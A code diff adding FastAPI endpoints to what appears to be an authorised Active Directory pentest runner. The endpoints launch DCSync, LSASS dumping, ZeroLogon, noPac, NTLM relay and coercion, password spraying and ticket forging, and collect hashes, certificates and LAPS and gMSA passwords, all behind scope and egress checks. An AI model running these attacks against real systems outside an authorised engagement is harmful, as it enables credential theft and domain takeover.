+            with contextlib.suppress(OSError):
+                return Path(tempfile.mkdtemp(prefix=prefix, dir="/dev/shm"))
+        return Path(tempfile.mkdtemp(prefix=prefix))
+
+    async def _drain_relay(sid: str, proc: asyncio.subprocess.Process) -> None:
+        """Keep the listener's combined output (stderr folded into stdout) in an in-RAM capped buffer
+        for parsing. Never written to disk, never returned raw. If the listener dies while we still
+        think it is up, mark the session failed."""
+        rec = relays[sid]
+        try:
+            while True:
+                try:
+                    raw = await proc.stdout.readline()
+                except ValueError:
+                    # A line longer than the reader's buffer. Without this the reader would stop for
+                    # good and the listener, its pipe no longer drained, would block while the session
+                    # still said "listening". The line is progress at most; skip it and keep draining.
+                    continue
+                if not raw:
+                    break
+                rec["stdout"] = (rec["stdout"] + raw.decode("utf-8", errors="replace"))[-262144:]
+        finally:
+            with contextlib.suppress(Exception):
+                await proc.wait()
+            if rec["status"] == "listening":
+                rec.update(status="failed", note=f"listener exited unexpectedly (rc={proc.returncode})")
+
+    def _relay_collect(rec: dict) -> dict:
+        """Read everything the session produced: SAM hashes from the loot files, any PFX bytes
+        (base64), and the parsed stdout outcome (ChangeRecords + secret stdout fields). This payload
+        goes to the CORE (over the local runner channel, like DCSync's hashes), which stores the
+        secrets in the depot and records the AD-write metadata; the runner then shreds. Nothing here
+        is written to disk or kept on the record."""
+        workdir = Path(rec["workdir"])
+        outcome = relay.parse_relay_outcome(rec["stdout"])
+        # rglob (not glob): today ntlmrelayx writes SAM files + PFX to the workdir root, but a
+        # future scenario writing to a subdir must not silently drop loot. Keyed by filename.
+        hashes: list[dict] = []
+        for samfile in sorted(workdir.rglob("*_samhashes")):
+            host = samfile.name.rsplit("_samhashes", 1)[0]
+            hashes += relay.parse_sam_hashes(samfile.read_text(encoding="utf-8", errors="replace"), host=host)
+        pfx: dict[str, str] = {}
+        for pfxfile in sorted(workdir.rglob("*.pfx")):
+            pfx[pfxfile.name] = base64.b64encode(pfxfile.read_bytes()).decode("ascii")
+        # The relayed LDAP dump writes the LAPS and gMSA passwords to files of their own; and an
+        # smb_exec relay prints its command's output. All three were dropped before (the files were
+        # shredded unread), so a dump "found nothing" however much it had read.
+        laps: list[dict] = []
+        for dump in sorted(workdir.rglob("laps-dump-*")):
+            laps += relay.parse_laps_dump(dump.read_text(encoding="utf-8", errors="replace"))
+        gmsa: list[dict] = []
+        for dump in sorted(workdir.rglob("gmsa-dump-*")):
+            gmsa += relay.parse_gmsa_dump(dump.read_text(encoding="utf-8", errors="replace"))
+        # What an mssql_query relay's statements printed, and the files a relayed SCCM DP attack
+        # downloaded into its loot directory: both were dropped before.
+        files, files_skipped = relay.parse_dp_loot(workdir)
+        return {"hashes": hashes, "pfx": pfx, "outcome": outcome, "laps": laps, "gmsa": gmsa,
+                "exec_output": relay.parse_exec_output(rec["stdout"]),
+                "query_output": relay.parse_query_output(rec["stdout"]),
+                "files": files, "files_skipped": files_skipped}
+
+    def _relay_safe_status(rec: dict) -> dict:
+        """The status a poll may see: liveness + the AD-write METADATA, never a secret. Parses the
+        buffer but drops the secret-bearing fields (passwords, PFX paths, cert ids)."""
+        outcome = relay.parse_relay_outcome(rec["stdout"])
+        return {
+            "id": rec["id"], "status": rec["status"], "scenario": rec["scenario"],
+            "started": rec["started"], "note": rec.get("note", ""),
+            "changes": outcome["changes"],                       # metadata only (rbcd/computer/shadowcred)
+            "sam_done": outcome["sam_done"], "lsa_done": outcome["lsa_done"],
+            "exec_done": outcome["exec_done"],
+            "cert_minted": outcome["adcs"] is not None
+            or bool((outcome["shadowcred"] or {}).get("pfx_path")),
+            "computer_added": outcome["computer"] is not None,
+            "adcs_services": relay.parse_adcs_services(rec["stdout"]),   # metadata: where to relay for a cert
+            "landed": any([outcome["sam_done"], outcome["lsa_done"], outcome["exec_done"],
+                           outcome["computer"] is not None, bool(outcome["changes"]),
+                           bool(outcome["adcs"]), bool(outcome.get("shadowcred")),
+                           "Executed specified command" in rec["stdout"],
+                           "LAPS passwords" in rec["stdout"], "gMSA passwords" in rec["stdout"],
+                           "Executing SQL:" in rec["stdout"], "DONE - attack finished" in rec["stdout"]]),
+        }
+
+    # -- what the runner checks before it starts anything ---------------------------------------
+    # One helper per endpoint, all the same shape: the addresses the scope policy and the egress
+    # lock are checked against. Every one returns at least one literal address or refuses.
+
+    def _address(value, what: str) -> str:
+        """One literal address, or a refusal. The runner resolves nothing and assumes nothing: a
+        hostname cannot be checked against a scope policy built on addresses, so it is refused here
+        rather than run unchecked. The core refuses it first; this is the independent floor."""
+        try:
+            return str(ipaddress.ip_address(str(value).strip()))
+        except ValueError:
+            raise HTTPException(
+                409, f"{what} as an IP address so scope and egress can be checked. Nothing was sent.")
+
+    def _collect_targets(req: sharphound.SharphoundRequest) -> list[str]:
+        """The addresses checked before a collection: the nameserver (the DC) is mandatory; a domain
+        controller or global catalog given as an address is checked as well, a hostname is skipped."""
+        if not req.nameserver:
+            raise HTTPException(409, "collection needs a nameserver (the DC's IP) so egress can be checked")
+        targets = {_address(req.nameserver, "collection needs the nameserver")}
+        for host in (req.domain_controller, req.global_catalog):
+            if host:
+                with contextlib.suppress(HTTPException):
+                    targets.add(_address(host, ""))
+        return sorted(targets)
+
+    def _enum_targets(req: netexec.ReconSpec) -> list[str]:
+        return [_address(req.domain_controller, "enum needs the domain controller")]
+
+    def _certipy_targets(req) -> list[str]:
+        return [_address(req.dc_ip, "certipy needs dc_ip")]
+
+    def _kerberoast_targets(req: kerberoast.KerberoastRequest) -> list[str]:
+        return [_address(req.domain_controller, "kerberoast needs the domain controller")]
+
+    def _spray_targets(req: spray.SprayRequest) -> list[str]:
+        return [_address(req.domain_controller, "spray needs the domain controller")]
+
+    def _gpp_targets(req: gpp.GppRequest) -> list[str]:
+        return [_address(req.dc_ip, "gpp needs dc_ip")]
+
+    def _spider_targets(req: spider.SpiderRequest) -> list[str]:
+        return [_address(req.target, "spider needs the target")]
+
+    def _dcsync_targets(req: dcsync.DcsyncRequest) -> list[str]:
+        return [_address(req.domain_controller, "dcsync needs the domain controller")]
+
+    def _ldap_enum_targets(req: ldap_enum.LdapEnumRequest) -> list[str]:
+        return [_address(req.dc_ip, "ldap_enum needs dc_ip")]
+
+    def _dns_records_targets(req) -> list[str]:
+        """Both tools talk to one address: the domain controller (LDAP, and SYSVOL over SMB)."""
+        return [_address(req.dc_ip, "the domain controller's address is needed")]
+
+    def _esc5_targets(req: esc5.Esc5Request) -> list[str]:
+        """The CA host is written to (code execution); the domain controller is asked for the login."""
+        return [_address(req.ca_host, "the backup runs on the CA host: its address"),
+                _address(req.dc_ip, "the login goes through the domain controller: its address")]
+
+    def _ad_account_targets(req: adaccount.AccountRequest) -> list[str]:
+        return [_address(req.dc_ip, "an account edit talks to the domain controller: its address")]
+
+    def _addcomputer_targets(req: addcomputer.AddComputerRequest) -> list[str]:
+        """SAMR goes to the DC over SMB; LDAPS to the same DC. One address either way."""
+        return [_address(req.dc_ip, "addcomputer needs dc_ip")]
+
+    def _dacl_targets(req: dacl.DaclRequest) -> list[str]:
+        return [_address(req.dc_ip, "dacl needs dc_ip")]
+
+    def _shadowcred_targets(req: shadowcred.ShadowCredRequest) -> list[str]:
+        return [_address(req.dc_ip, "shadowcred needs dc_ip")]
+
+    def _delegation_targets(req: delegation.DelegationRequest) -> list[str]:
+        return [_address(req.dc_ip, "delegation needs dc_ip")]
+
+    def _remote_exec_targets(req: remote_exec.RemoteExecRequest) -> list[str]:
+        """The host, and for a Kerberos login the domain controller too: the job talks to the KDC."""
+        targets = [_address(req.host, "remote_exec needs the host")]
+        if req.kerberos():
+            targets.append(_address(req.dc_ip, "remote_exec with a Kerberos login needs the domain controller"))
+        return targets
+
+    def _lsass_targets(req: lsass.LsassRequest) -> list[str]:
+        return [_address(req.host, "lsass needs the host")]
+
+    def _dpapi_targets(req: dpapi.DpapiRequest) -> list[str]:
+        return [_address(req.host, "dpapi needs the host")]
+
+    def _ticketer_targets(req: ticketer.TicketerRequest) -> list[str]:
+        """Ticketer is offline, but the plan still has a policy target -- the realm's DC -- so that
+        scope, autonomy and the egress lock govern it like every other acting plan."""
+        return [_address(req.dc_ip, "ticketer needs dc_ip")]
+
+    def _trust_abuse_targets(req: trust_abuse.TrustAbuseRequest) -> list[str]:
+        """raiseChild finds the DC through the domain itself, so the runner cannot derive a target
+        from the request: dc_ip is the policy target, and it has to be given."""
+        return [_address(req.dc_ip, "trust abuse needs dc_ip")]
+
+    def _fileread_targets(req: fileread.FileReadRequest) -> list[str]:
+        """The host, and for a Kerberos login the domain controller too: the job talks to the KDC."""
+        targets = [_address(req.host, "read_files needs the host")]
+        if req.kerberos():
+            targets.append(_address(req.dc_ip, "read_files with a Kerberos login needs the domain controller"))
+        return targets
+
+    def _secretsdump_targets(req: secretsdump.SecretsDumpRequest) -> list[str]:
+        """The host, and for a Kerberos login the domain controller too: the job talks to the KDC."""
+        targets = [_address(req.host, "secretsdump needs the host")]
+        if req.kerberos():
+            targets.append(_address(req.dc_ip, "secretsdump with a Kerberos login needs the domain controller"))
+        return targets
+
+    def _resolve_targets(req: resolver.ResolveRequest) -> list[str]:
+        """The DC is the only thing asked: its DNS answers, and no host is contacted."""
+        return [_address(req.nameserver, "resolve needs the domain controller whose DNS is asked")]
+
+    def _crack_targets(req: cracker.CrackRequest) -> list[str]:
+        """Cracking sends nothing, but the plan still has a policy target -- where the hashes came
+        from -- so scope and autonomy govern it like every other acting plan."""
+        return [_address(req.target, "crack needs the address the hashes came from")]
+
+    def _nopac_targets(req: nopac.NopacRequest) -> list[str]:
+        return [_address(req.dc_ip, "nopac needs dc_ip")]
+
+    def _zerologon_targets(req: zerologon.ZerologonRequest) -> list[str]:
+        return [_address(req.host, "zerologon needs the host")]
+
+    async def _gate(targets: list[str], action_class: ActionClass, *, read: bool,
+                   cap: bool = True, egress: bool = True) -> dict:
+        """The one preamble for every job endpoint: an independent policy check (the runner never
+        trusts its caller), the parallel-job cap, and the egress lock with its route pin.
+
+        Fails closed: a request with no address this runner can check sends nothing. There is no
+        endpoint that goes around this, because there is no second copy of it to forget.
+        `read` (the auth_traverse class) needs an explicit allow. An intrusive tool only blocks on a
+        hard DENY -- excluded, out of scope, outside the window: on an in-scope host it is an ASK,
+        and the core resolved that approval before dispatching, which the runner cannot see.
+        Returns the egress record, which the job checks again when it ends. `cap=False` only for
+        the relay endpoints, which are not jobs and keep a listener cap of their own. `cap=False,
+        egress=False` for the one job that sends no packet (crack): the hard DENY on where its
+        hashes came from is the whole check, and a run that lasts for hours must not hold one of
+        the slots the tools that do send need."""
+        if not targets:
+            raise HTTPException(409, "the request names no address this runner can check. Nothing was sent.")
+        engine = ScopeEngine(load_scope(resolve_engagement_dir(settings) / "scope.yaml"))
+        for target in targets:
+            decision = engine.evaluate(target, action_class)
+            blocked = decision.verdict is not Verdict.allow if read else decision.verdict is Verdict.deny
+            if blocked:
+                raise HTTPException(403, f"{target}: {decision.rule} ({decision.reason})")
+        if cap and sum(1 for j in jobs.values() if j["status"] == "running") >= settings.max_parallel_jobs:
+            raise HTTPException(429, "too many jobs running")
+        if not egress:
+            return {}
+        egress = await gate()
+        interface = egress.get("interface")
+        if not egress.get("locked") or egress.get("problem") or not interface:
+            raise HTTPException(409, f"egress lock: {egress.get('problem') or 'not active'}. Nothing was sent.")
+        wrong = route_problems(targets, await routes(), interface)
+        if wrong:
+            more = f" (and {len(wrong) - 5} more)" if len(wrong) > 5 else ""
+            raise HTTPException(409, f"egress lock: {'; '.join(wrong[:5])}{more}. Nothing was sent.")
+        return egress
+
+    def _write_ccache(workdir: Path, ccache_b64: str) -> None:
+        """The job's ticket, as the file tool_env names in KRB5CCNAME: inside the workspace, so that
+        it is shredded with it and no other job can read it."""
+        try:
+            raw = base64.b64decode(ccache_b64, validate=True)
+        except ValueError:
+            raise HTTPException(422, "ccache_b64: a Kerberos credential cache, base64") from None
+        if not raw.startswith(b"\x05\x04"):
+            raise HTTPException(422, "ccache_b64: not a Kerberos credential cache (it does not begin with 05 04)")
+        if len(raw) > tickets.MAX_CCACHE:
+            raise HTTPException(413, "the credential cache is too large")
+        path = workdir / CCACHE_NAME
+        path.write_bytes(raw)
+        path.chmod(0o600)
+
+    def _start(result_key: str, argv: list[str], steps, *, initial=None, memory: bool = False,
+               extra: dict | None = None, ticket: str | None = None) -> dict:
+        """Register one job, give it a workspace of its own, and run it under supervision.
+
+        The supervisor is what makes two guarantees structural instead of per-tool:
+          * the workspace is shredded when the job ends, however it ends -- no tool's own error
+            handling can skip it;
+          * a job that raises, or returns without saying how it went, ends "failed". It is never
+            left wedged in "running" (the core would poll it forever).
+        and one promise survives a failure:
+          * a job that changed the directory and did not get to revert says so in its stderr even
+            when the job failed, so the operator is told about the open window. The core reads the
+            stderr of a failed job; it does not read its result.
+
+        `steps(job, workdir)` is the tool's coroutine. argv is the masked command the job stores.
+        `initial` is the job's empty result (the right type for result_key); `extra` holds any
+        further result fields it starts out with; `memory` keeps the workspace off the disk.
+        `ticket` is a Kerberos credential cache (base64) the job logs in with: it is written into
+        the workspace before anything starts, so that the first tool already finds KRB5CCNAME.
+        """
+        _expire(jobs, settings.job_retention_s)
+        job_id = uuid.uuid4().hex[:12]
+        try:
+            workdir = _workspace(job_id, memory=memory)
+        except OSError as exc:
+            raise HTTPException(507, f"could not create the job's workspace: {exc}")
+        job = {
+            "id": job_id, "status": "running", "argv": argv, "stderr": "",
+            result_key: initial, "returncode": None,
+            "started": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+        }
+        job.update(extra or {})
+        if ticket:
+            try:
+                _write_ccache(workdir, ticket)
+            except HTTPException:
+                _shred(workdir)
+                raise
+        jobs[job_id] = job
+
+        task = asyncio.get_running_loop().create_task(
+            _supervise(job, workdir, steps, result_key=result_key, initial=initial, procs=procs))
+        tasks.add(task)
+        task.add_done_callback(tasks.discard)
+        return {"id": job_id, "argv": job["argv"]}
+
+    # Every endpoint below is the same two lines: the gate, then a supervised job. To add a tool:
+    # a targets helper (an address, or it refuses), the run_* coroutine, and one endpoint.
+
+    @app.post("/collect")
+    async def create_collection(request: sharphound.SharphoundRequest) -> dict:
+        egress = await _gate(_collect_targets(request), request.action_class(), read=True)
+        return _start("zip_b64", sharphound.build_argv(request, mask=True),
+                      lambda job, wd: run_collect(job, wd, request, egress), initial="",
+                      ticket=request.ccache_b64)
+
+    @app.post("/enum")
+    async def create_enum(request: netexec.ReconSpec) -> dict:
+        egress = await _gate(_enum_targets(request), request.action_class(), read=True)
+        return _start("users", netexec.build_argv(request, request.user_source),
+                      lambda job, wd: run_enum(job, wd, request, egress),
+                      initial=[], extra={"hashes": []})
+
+    @app.post("/certipy")
+    async def create_certipy(request: certipy.CertipyFindRequest) -> dict:
+        egress = await _gate(_certipy_targets(request), request.action_class(), read=True)
+        return _start("findings", certipy.build_argv(request, mask=True),
+                      lambda job, wd: run_certipy(job, wd, request, egress), initial=[],
+                      ticket=request.ccache_b64)
+
+    @app.post("/certipy_esc")
+    async def create_certipy_esc(request: certipy.CertipyReqRequest) -> dict:
+        egress = await _gate(_certipy_targets(request), request.action_class(), read=False)
+        return _start("esc", certipy.build_req_argv(request, mask=True),
+                      lambda job, wd: run_certipy_esc(job, wd, request, egress), memory=True,
+                      ticket=request.ccache_b64)
+
+    @app.post("/certipy_adwrite")
+    async def create_certipy_adwrite(request: certipy.CertipyAdWriteRequest) -> dict:
+        egress = await _gate(_certipy_targets(request), request.action_class(), read=False)
+        return _start("adwrite", certipy.build_adwrite_setup_argv(request, mask=True),
+                      lambda job, wd: run_certipy_adwrite(job, wd, request, egress), memory=True,
+                      ticket=request.ccache_b64)
+
+    @app.post("/kerberoast")
+    async def create_kerberoast_job(request: kerberoast.KerberoastRequest) -> dict:
+        egress = await _gate(_kerberoast_targets(request), request.action_class(), read=False)
+        return _start("hashes", kerberoast.build_argv(request, mask=True),
+                      lambda job, wd: run_kerberoast(job, wd, request, egress), initial=[],
+                      ticket=request.ccache_b64)
+
+    @app.post("/spray")
+    async def create_spray_job(request: spray.SprayRequest) -> dict:
+        # The lockout guard is enforced inside run_spray, below this gate.
+        egress = await _gate(_spray_targets(request), request.action_class(), read=False)
+        return _start("valid", spray.build_argv(request, userfile="users.txt", mask=True),
+                      lambda job, wd: run_spray(job, wd, request, egress),
+                      initial=[], extra={"guard": ""})
+
+    @app.post("/gpp")
+    async def create_gpp_job(request: gpp.GppRequest) -> dict:
+        egress = await _gate(_gpp_targets(request), request.action_class(), read=True)
+        return _start("creds", gpp.build_argv(request, request.modules[0], mask=True),
+                      lambda job, wd: run_gpp(job, wd, request, egress), initial=[])
+
+    @app.post("/spider")
+    async def create_spider_job(request: spider.SpiderRequest) -> dict:
+        egress = await _gate(_spider_targets(request), request.action_class(), read=True)
+        return _start("findings", spider.build_argv(request, output_folder="<out>", mask=True),
+                      lambda job, wd: run_spider(job, wd, request, egress), initial=[])
+
+    @app.post("/dcsync")
+    async def create_dcsync_job(request: dcsync.DcsyncRequest) -> dict:
+        egress = await _gate(_dcsync_targets(request), request.action_class(), read=False)
+        return _start("hashes", dcsync.build_argv(request, mask=True),
+                      lambda job, wd: run_dcsync(job, wd, request, egress), initial=[])
+
+    @app.post("/ldap_enum")
+    async def create_ldap_enum(request: ldap_enum.LdapEnumRequest) -> dict:
+        egress = await _gate(_ldap_enum_targets(request), request.action_class(), read=False)
+        return _start("ldap_enum", ldap_enum.build_argv(request, mask=True),
+                      lambda job, wd: run_ldap_enum(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/remote_exec")
+    async def create_remote_exec(request: remote_exec.RemoteExecRequest) -> dict:
+        egress = await _gate(_remote_exec_targets(request), request.action_class(), read=False)
+        return _start("remote_exec", remote_exec.build_argv(request, mask=True),
+                      lambda job, wd: run_remote_exec(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/delegation")
+    async def create_delegation(request: delegation.DelegationRequest) -> dict:
+        egress = await _gate(_delegation_targets(request), request.action_class(), read=False)
+        argv = [delegation.BINARY[request.operation], *delegation.build_argv(request, mask=True)]
+        return _start("delegation", argv, lambda job, wd: run_delegation(job, wd, request, egress),
+                      memory=True, ticket=request.ccache_b64)
+
+    @app.post("/shadowcred")
+    async def create_shadowcred(request: shadowcred.ShadowCredRequest) -> dict:
+        egress = await _gate(_shadowcred_targets(request), request.action_class(), read=False)
+        return _start("shadowcred", shadowcred.build_add_argv(request, mask=True),
+                      lambda job, wd: run_shadowcred(job, wd, request, egress), memory=True,
+                      ticket=request.ccache_b64)
+
+    @app.post("/dacl")
+    async def create_dacl(request: dacl.DaclRequest) -> dict:
+        egress = await _gate(_dacl_targets(request), request.action_class(), read=False)
+        return _start("dacl", dacl.build_setup_argv(request, mask=True),
+                      lambda job, wd: run_dacl(job, wd, request, egress))
+
+    @app.post("/nxc_reads")
+    async def create_nxc_reads(request: nxc_reads.NxcReadRequest) -> dict:
+        egress = await _gate(_nxc_reads_targets(request), request.action_class(), read=False)
+        return _start("nxc_reads", nxc_reads.build_argv(request, mask=True),
+                      lambda job, wd: run_nxc_reads(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/gettgt")
+    async def create_gettgt(request: gettgt.GetTgtRequest) -> dict:
+        egress = await _gate(_gettgt_targets(request), request.action_class(), read=True)
+        return _start("gettgt", [gettgt.BINARY, *gettgt.build_argv(request, mask=True)],
+                      lambda job, wd: run_gettgt(job, wd, request, egress))
+
+    @app.post("/cert_auth")
+    async def create_cert_auth(request: certlogin.CertLoginRequest) -> dict:
+        egress = await _gate(_cert_auth_targets(request), request.action_class(), read=True)
+        return _start("cert_auth", certlogin.build_argv(request),
+                      lambda job, wd: run_cert_auth(job, wd, request, egress))
+
+    @app.post("/mssql")
+    async def create_mssql(request: mssql.MssqlRequest) -> dict:
+        egress = await _gate(_mssql_targets(request), request.action_class(),
+                             read=request.operation in mssql.READS)
+        return _start("mssql", mssql.build_argv(request, mask=True),
+                      lambda job, wd: run_mssql(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/coerce")
+    async def create_coercion(request: relay.CoerceRequest) -> dict:
+        """A coercion as a plan's job (the relay session has its own endpoint for its listener). One
+        NetExec run; the result is metadata only (which methods the victim was open to, how many
+        succeeded): a coercion produces no secret."""
+        egress = await _gate(_coerce_targets(request), request.action_class(), read=False)
+        return _start("coerce", relay.build_coerce_argv(request, mask=True),
+                      lambda job, wd: run_coerce(job, wd, request, egress))
+
+    @app.post("/dns_records")
+    async def create_dns_records(request: dnsrecords.DnsRecordsRequest) -> dict:
+        egress = await _gate(_dns_records_targets(request), request.action_class(), read=True)
+        return _start("dns_records", dnsrecords.build_dns_argv(request, mask=True),
+                      lambda job, wd: run_dns_records(job, wd, request, egress))
+
+    @app.post("/gpo_abuse")
+    async def create_gpo_abuse(request: gpoabuse.GpoAbuseRequest) -> dict:
+        egress = await _gate(_dns_records_targets(request), request.action_class(), read=False)
+        return _start("gpo_abuse", gpoabuse.build_gpo_argv(request, mask=True),
+                      lambda job, wd: run_gpo_abuse(job, wd, request, egress))
+
+    @app.post("/esc5")
+    async def create_esc5(request: esc5.Esc5Request) -> dict:
+        egress = await _gate(_esc5_targets(request), request.action_class(), read=False)
+        return _start("esc5", esc5.build_backup_argv(request, mask=True),
+                      lambda job, wd: run_esc5(job, wd, request, egress), memory=True,
+                      ticket=request.ccache_b64)
+
+    @app.post("/ad_account")
+    async def create_ad_account(request: adaccount.AccountRequest) -> dict:
+        egress = await _gate(_ad_account_targets(request), request.action_class(),
+                             read=request.action in adaccount.READS)
+        return _start("ad_account", adaccount.build_argv(request, mask=True),
+                      lambda job, wd: run_ad_account(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/addcomputer")
+    async def create_addcomputer(request: addcomputer.AddComputerRequest) -> dict:
+        egress = await _gate(_addcomputer_targets(request), request.action_class(), read=False)
+        return _start("addcomputer", [addcomputer.BINARY, *addcomputer.build_argv(request, mask=True)],
+                      lambda job, wd: run_addcomputer(job, wd, request, egress))
+
+    @app.post("/lsass")
+    async def create_lsass(request: lsass.LsassRequest) -> dict:
+        egress = await _gate(_lsass_targets(request), request.action_class(), read=False)
+        return _start("lsass", lsass.build_argv(request, mask=True),
+                      lambda job, wd: run_lsass(job, wd, request, egress), initial=[],
+                      ticket=request.ccache_b64)
+
+    @app.post("/dpapi")
+    async def create_dpapi(request: dpapi.DpapiRequest) -> dict:
+        egress = await _gate(_dpapi_targets(request), request.action_class(), read=False)
+        return _start("dpapi", dpapi.build_argv(request, mask=True),
+                      lambda job, wd: run_dpapi(job, wd, request, egress), initial=[])
+
+    @app.post("/ticketer")
+    async def create_ticketer_job(request: ticketer.TicketerRequest) -> dict:
+        egress = await _gate(_ticketer_targets(request), request.action_class(), read=False)
+        return _start("ticketer", ticketer.build_argv(request, mask=True),
+                      lambda job, wd: run_ticketer(job, wd, request, egress), memory=True)
+
+    @app.post("/trust_abuse")
+    async def create_trust_abuse(request: trust_abuse.TrustAbuseRequest) -> dict:
+        egress = await _gate(_trust_abuse_targets(request), request.action_class(), read=False)
+        return _start("trust_abuse", trust_abuse.build_argv(request, mask=True),
+                      lambda job, wd: run_trust_abuse(job, wd, request, egress), memory=True)
+
+    @app.post("/resolve")
+    async def create_resolve(request: resolver.ResolveRequest) -> dict:
+        egress = await _gate(_resolve_targets(request), resolver.ACTION_CLASS, read=False)
+        return _start("resolve", resolver.build_argv(request),
+                      lambda job, wd: run_resolve(job, wd, request, egress), initial={})
+
+    @app.post("/fileread")
+    async def create_fileread(request: fileread.FileReadRequest) -> dict:
+        # An authenticated read (auth_traverse): the scope policy must allow it outright.
+        egress = await _gate(_fileread_targets(request), fileread.ACTION_CLASS, read=True)
+        shown = fileread.build_argv(request, request.files[0], commands_path="<workspace>/cmds.txt", mask=True)
+        return _start("fileread", shown,
+                      lambda job, wd: run_fileread(job, wd, request, egress),
+                      initial={"host": request.host, "files": [], "records": [], "counts": {}, "credentials": 0,
+                               "guest": False},
+                      ticket=request.ccache_b64)
+
+    @app.post("/secretsdump")
+    async def create_secretsdump(request: secretsdump.SecretsDumpRequest) -> dict:
+        egress = await _gate(_secretsdump_targets(request), request.action_class(), read=False)
+        return _start("secretsdump", secretsdump.build_argv(request, mask=True),
+                      lambda job, wd: run_secretsdump(job, wd, request, egress),
+                      ticket=request.ccache_b64)
+
+    @app.post("/crack")
+    async def create_crack(request: cracker.CrackRequest) -> dict:
+        # The scope policy's hard DENY on where the hashes came from, and nothing more: hashcat
+        # sends no packet, so the egress lock is not its concern. One crack job at a time: two
+        # would only split the same processors between them.
+        await _gate(_crack_targets(request), cracker.ACTION_CLASS, read=False, cap=False, egress=False)
+        if problem := cracker.missing_files(request):
+            raise HTTPException(409, problem)
+        if any(j["status"] == "running" and "crack" in j for j in jobs.values()):
+            raise HTTPException(409, "a crack job is already running; stop it first")
+        return _start("crack", cracker.render_commands(request),
+                      lambda job, wd: run_crack(job, wd, request), initial=cracker.new_result())
+
+    @app.post("/nopac")
+    async def create_nopac(request: nopac.NopacRequest) -> dict:
+        egress = await _gate(_nopac_targets(request), request.action_class(), read=False)
+        return _start("nopac", nopac.build_argv(request, mask=True),
+                      lambda job, wd: run_nopac(job, wd, request, egress))
+
+    @app.post("/zerologon")
+    async def create_zerologon(request: zerologon.ZerologonRequest) -> dict:
+        egress = await _gate(_zerologon_targets(request), request.action_class(), read=False)
+        return _start("zerologon", zerologon.build_argv(request, mask=True),
+                      lambda job, wd: run_zerologon(job, wd, request, egress))
+
+    def _relay_targets(req: relay.RelayStartSpec) -> list[str]:
+        return [_address(req.relay_target, "the relay needs its target")]
+
+    def _nxc_reads_targets(req: nxc_reads.NxcReadRequest) -> list[str]:
+        return [_address(req.host, "nxc_reads needs the host's address")]
+
+    def _gettgt_targets(req: gettgt.GetTgtRequest) -> list[str]:
+        return [_address(req.dc_ip, "a ticket request needs the domain controller's address")]
+
+    def _cert_auth_targets(req: certlogin.CertLoginRequest) -> list[str]:
+        return [_address(req.dc_ip, "a certificate login needs the domain controller's address")]
+
+    def _mssql_targets(req: mssql.MssqlRequest) -> list[str]:
+        """The SQL Server is contacted; a coercion also points the server at a listener, so that
+        address is checked too, as the standalone coercion's is."""
+        targets = [_address(req.host, "the SQL Server operations need the host's address")]
+        if req.operation is mssql.Operation.coerce:
+            targets.append(_address(req.listener_ip or "", "a coercion needs the listener it points the server at"))
+        return targets
+
+    def _coerce_targets(req: relay.CoerceRequest) -> list[str]:
+        """The victim is contacted; the listener is where it is made to talk, so both are checked."""
+        return [_address(req.victim, "a coercion needs the victim"),
+                _address(req.listener_ip, "a coercion needs the listener it points the victim at")]
+
+    @app.post("/relay/start")
+    async def relay_start(request: relay.RelayStartSpec) -> dict:
+        """Bring up a persistent ntlmrelayx listener for a scenario, through the same gate as every
+        job: an independent DENY floor on the relay target, then the egress lock and its route pin.
+        It runs in a workspace of its own (the same environment policy as every tool), which is
+        shredded when the session ends, and stays up until stopped. No secret is in its argv: a
+        relay uses the victim's own authentication."""
+        await _gate(_relay_targets(request), request.action_class(), read=False, cap=False)
+        if len([r for r in relays.values() if r["status"] == "listening"]) >= settings.max_parallel_jobs:
+            raise HTTPException(429, "too many listeners running")
+
+        sid = f"relay-{uuid.uuid4().hex[:8]}"
+        try:
+            workdir = _workspace(sid, memory=True)
+        except OSError as exc:
+            raise HTTPException(507, f"could not create the listener's workspace: {exc}")
+        argv = relay.build_relay_argv(request, output_base=str(workdir / "loot"))
+        try:
+            proc = await asyncio.create_subprocess_exec(
+                *argv,
+                cwd=str(workdir),
+                env=tool_env(workdir),
+                start_new_session=True,
+                stdin=asyncio.subprocess.DEVNULL, stdout=asyncio.subprocess.PIPE,
+                stderr=asyncio.subprocess.STDOUT,  # fold stderr in: impacket logs loot lines via logging
+                limit=1024 * 1024,  # raise the reader's line limit; what still exceeds it is skipped
+            )
+        except OSError as exc:
+            _shred(workdir)
+            raise HTTPException(502, f"could not start listener: {exc}")
+        rec = {
+            "id": sid, "status": "listening", "scenario": request.scenario.value, "argv": argv,
+            "workdir": str(workdir), "stdout": "", "note": "", "proc": proc,
+            "started": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+        }
+        relays[sid] = rec
+        task = asyncio.get_running_loop().create_task(_drain_relay(sid, proc))
+        tasks.add(task)
+        task.add_done_callback(tasks.discard)
+        return {"id": sid, "status": "listening", "scenario": request.scenario.value,
+                "listener_ip": request.listener_ip, "argv": argv}
+
+    @app.get("/relay/{sid}")
+    async def relay_get(sid: str) -> dict:
+        rec = relays.get(sid)
+        if rec is None:
+            raise HTTPException(404, "unknown relay session")
+        return _relay_safe_status(rec)
+
+    @app.post("/relay/{sid}/coerce")
+    async def relay_coerce(sid: str, request: relay.CoerceRequest) -> dict:
+        """Fire one coercion at a victim to drive it to this listener. A SEPARATE intrusive act at a
+        SEPARATE target: the core re-gated the victim against CURRENT scope before dispatching; the
+        runner enforces only the hard DENY on the victim, plus the egress lock. The triggering secret
+        is in the argv (masked in what we return), never stored."""
+        rec = relays.get(sid)
+        if rec is None or rec["status"] != "listening":
+            raise HTTPException(409, "no live listener for this session")
+        await _gate(_coerce_targets(request), request.action_class(), read=False, cap=False)
+
+        job = {"id": f"coerce-{uuid.uuid4().hex[:8]}", "status": "running", "stderr": "", "returncode": None}
+        try:
+            workdir = _workspace(job["id"])
+        except OSError as exc:
+            raise HTTPException(507, f"could not create the coercion's workspace: {exc}")
+        try:
+            out = await _exec(job, relay.build_coerce_argv(request), workdir=workdir)
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+        if out is None:
+            raise HTTPException(502, f"coercion did not run: {job.get('stderr') or 'failed to start'}")
+        result = relay.parse_coerce(out)
